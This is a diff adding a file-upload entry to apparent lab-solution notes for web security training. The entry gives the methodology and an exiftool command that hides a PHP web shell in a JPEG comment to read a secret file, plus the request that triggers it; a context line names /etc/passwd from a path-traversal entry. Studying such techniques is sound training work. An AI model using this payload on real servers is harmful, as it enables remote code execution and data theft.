@@ -74,3 +74,23 @@ filename=/etc/passwd
 ```
 
 ---
+
+## File upload vulnerabilities
+
+### Remote code execution via polyglot web shell upload
+
+**Methodology:** Server validates image content, so embed the PHP payload in the image's `Comment` EXIF field with ExifTool and save as `.php` (polyglot). Upload as avatar, then request the file and read the secret between the START/END markers in the response.
+
+**Payload(s):**
+
+Polyglot PHP/JPG via ExifTool:
+```
+exiftool -Comment="<?php echo 'START ' . file_get_contents('/home/carlos/secret') . ' END'; ?>" <YOUR-INPUT-IMAGE>.jpg -o polyglot.php
+```
+
+Then fetch:
+```
+GET /files/avatars/polyglot.php
+```
+
+---
